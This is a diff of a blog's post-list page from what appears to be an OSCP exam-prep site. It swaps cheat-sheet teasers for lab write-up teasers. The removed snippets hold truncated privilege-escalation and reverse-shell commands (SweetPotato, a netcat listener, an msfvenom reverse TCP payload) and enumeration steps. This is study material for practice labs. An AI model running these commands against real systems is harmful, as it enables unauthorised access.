@@ -181,7 +181,7 @@
     
       <article class="post on-list">
         <h1 class="post-title">
-          <a href="/posts/oscp---cheat-sheet---active-directory/">OSCP - Cheat Sheet - Active Directory</a>
+          <a href="/posts/oscp---access---ad/">OSCP - Access - AD</a>
         </h1>
         <div class="post-meta"></div>
 
@@ -198,21 +198,22 @@
 
         <div class="post-content">
           
-            HackTricks - AD Methodology
-Initial Access whoami, whoami /all whoami /priv SeImpersonatePrivilege Run SweetPotato ./sweetpotato.exe -a &amp;quot;C:\Users\Public\revshell.exe&amp;quot; FullPowers tool How to use potatoes &amp;amp; - Pre-compiled Potatoes How to use Juicy/Rogue Potato &amp;amp; Printspoofer …
+            Improved skills PHP bypasses Windows PrivEsc SeManageVolume Privilege Abuse Used tools nmap python powershell Information Gathering Scanned all TCP ports:
+sudo nmap -p- -vvv -oN access.nmap 192.168.230.187 Enumerated open TCP ports:
+PORT STATE SERVICE REASON 53/tcp open domain syn-ack ttl 125 80/tcp …
           
         </div>
 
         
           <div>
-            <a class="read-more button inline" href="/posts/oscp---cheat-sheet---active-directory/">[Read more]</a>
+            <a class="read-more button inline" href="/posts/oscp---access---ad/">[Read more]</a>
           </div>
         
       </article>
     
       <article class="post on-list">
         <h1 class="post-title">
-          <a href="/posts/oscp---cheat-sheet---core/">OSCP - Cheat Sheet - Core</a>
+          <a href="/posts/oscp---active-directory/">OSCP - Active Directory</a>
         </h1>
         <div class="post-meta"></div>
 
@@ -229,21 +230,21 @@ Initial Access whoami, whoami /all whoami /priv SeImpersonatePrivilege Run Sweet
 
         <div class="post-content">
           
-            Pre-Exam Download the resources from the dedicated lab clients; Document your report as you go during the exam Do a practice exam! Setup Create directories: mkdir dc host1 host2
-Create sub directories: mkdir enu loot files exploits Setup hostnames: sudo nano /etc/hosts then add host/kali IPs Quick …
+            Tags: OSCP
+TJ Null - 6 Access - Intermediate Hokkaido - Intermediate Resourced - Intermediate Heist - Hard Vault - Hard Nagoya - Hard 
           
         </div>
 
         
           <div>
-            <a class="read-more button inline" href="/posts/oscp---cheat-sheet---core/">[Read more]</a>
+            <a class="read-more button inline" href="/posts/oscp---active-directory/">[Read more]</a>
           </div>
         
       </article>
     
       <article class="post on-list">
         <h1 class="post-title">
-          <a href="/posts/oscp---cheat-sheet---linux/">OSCP - Cheat Sheet - Linux</a>
+          <a href="/posts/oscp---algernon---windows/">OSCP - Algernon - Windows</a>
         </h1>
         <div class="post-meta"></div>
 
@@ -260,21 +261,20 @@ Create sub directories: mkdir enu loot files exploits Setup hostnames: sudo nano
 
         <div class="post-content">
           
-            Initial Access Launch Netcat Listener: nc -nvlp 1234 Launch HTML server: `python3 -m http.server 80 Launch Python Virtual Environment:
-cd ~/py `python3 -m venv venv source bin/activate Run enum4linux-ng: enum4linux-ng -A 192.168.x.xRun enum4linux:enum4linux 192.168.x.x` (Run both tools) PrivEsc …
+            Algernon This was my first shift across from Linux into Windows, and I&amp;rsquo;ll freely admit to being a little overwhelmed at all the open ports and not knowing quite where to start. Realising the FTP had an anonymous login was straight forward, and identifiying the admin user from the logs was …
           
         </div>
 
         
           <div>
-            <a class="read-more button inline" href="/posts/oscp---cheat-sheet---linux/">[Read more]</a>
+            <a class="read-more button inline" href="/posts/oscp---algernon---windows/">[Read more]</a>
           </div>
         
       </article>
     
       <article class="post on-list">
         <h1 class="post-title">
-          <a href="/posts/oscp---cheat-sheet---windows/">OSCP - Cheat Sheet - Windows</a>
+          <a href="/posts/oscp---astronaut---linux/">OSCP - Astronaut - Linux</a>
         </h1>
         <div class="post-meta"></div>
 
@@ -291,13 +291,14 @@ cd ~/py `python3 -m venv venv source bin/activate Run enum4linux-ng: enum4linux-
 
         <div class="post-content">
           
-            Quick Reference dir /s/b local.txt - Usually C:\ or C:\users\username\desktop\ dir /s/b proof.txt - Usually C:\Users\Administrator\Desktop\ dir /s/b *.txt RDP: xfreerdp /u:username /p:password /v:192.168.x.x /cert:ignore RevShell.exe: msfvenom -p windows/shell_reverse_tcp LHOST=192.168. LPORT=4444 …
+            Astronaut Much quicker and more useful experience than Exfiltrated. Did my own enumeration, and used the walkthrough only as a guide when getting stuck.
+Discovering &amp;ldquo;blind&amp;rdquo; exploits was interesting, however it made sense that if the exploit isn&amp;rsquo;t generating any output and not …
           
         </div>
 
         
           <div>
-            <a class="read-more button inline" href="/posts/oscp---cheat-sheet---windows/">[Read more]</a>
+            <a class="read-more button inline" href="/posts/oscp---astronaut---linux/">[Read more]</a>
           </div>
         
       </article>
